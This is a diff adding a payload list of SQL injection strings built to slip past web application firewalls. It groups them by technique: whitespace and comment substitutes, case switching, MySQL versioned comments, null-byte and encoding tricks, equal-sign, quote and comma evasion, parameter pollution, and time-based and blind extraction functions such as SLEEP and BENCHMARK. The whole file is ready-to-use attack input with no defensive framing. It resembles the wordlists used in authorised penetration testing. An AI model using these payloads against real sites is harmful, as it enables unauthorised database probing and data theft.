@@ -1,0 +1,68 @@
+# SQL Injection - WAF Bypass Payloads
+# Space alternatives
+'/**/AND/**/SLEEP(5)--
+'%09AND%09SLEEP(5)--
+'%0aAND%0aSLEEP(5)--
+'%0dAND%0dSLEEP(5)--
+'%0cAND%0cSLEEP(5)--
+'%a0AND%a0SLEEP(5)--
+'+(SELECT+SLEEP(5))--
+'AND(SELECT(SLEEP(5)))--
+' AND (SLEEP(5))--
+``AND``SLEEP(5)--
+
+# Keyword evasion - Case switching
+' AnD SlEeP(5)--
+SeLeCt UnIoN SeLeCt
+
+# MySQL versioned comments
+/*!50000UNION*//*!50000SELECT*/1,2,3--
+/*!50000SELECT*/ /*!50000SLEEP*/(5)
+/*!00000SELECT*/ /*!00000SLEEP*/(5)
+
+# Keyword evasion - Double writing
+UNIUNIONON SELSELECTECT
+WHWHEREEERE
+
+# Keyword evasion - Null byte
+SEL%00ECT
+UNI%00ON
+SLE%00EP
+
+# Keyword evasion - Encoding
+SEL<>ECT
+UN/**/ION
+SELE%63T
+
+# Equal sign evasion
+' AND 1 LIKE 1--
+' AND 1 REGEXP '^1$'--
+' AND 1 BETWEEN 1 AND 1--
+' AND 1 IN (1)--
+id=1 AND 2>1
+id=1 AND 3<5
+
+# Quote evasion
+' AND ASCII(SUBSTRING(database(),1,1))>100--   # No quotes needed for database()
+' AND 0x74657374=0x74657374--                    # Hex instead of 'test'
+
+# Comma evasion
+' UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c--
+' UNION SELECT * FROM ((SELECT 1)a CROSS JOIN (SELECT 2)b)--
+
+# HTTP Parameter Pollution
+id=1&id=2' AND SLEEP(5)--                          # Some WAFs check first, server uses last
+id=1/*&id=*/AND SLEEP(5)--                          # Comment injection
+id=1'%2bAND SLEEP(5)--                                # URL encoding +
+
+# Chunked transfer encoding
+# (Use Burp Extension or custom script)
+# Transfer-Encoding: chunked
+
+# Alternative functions
+AND SUBSTR(database(),1,1)='a'--
+AND MID(database(),1,1)='a'--
+AND LEFT(database(),1)='a'--
+AND IF(1=1,SLEEP(5),0)--
+AND BENCHMARK(5000000,MD5('a'))--
+AND (SELECT 'a' RLIKE CONCAT('.',(SELECT database())))--
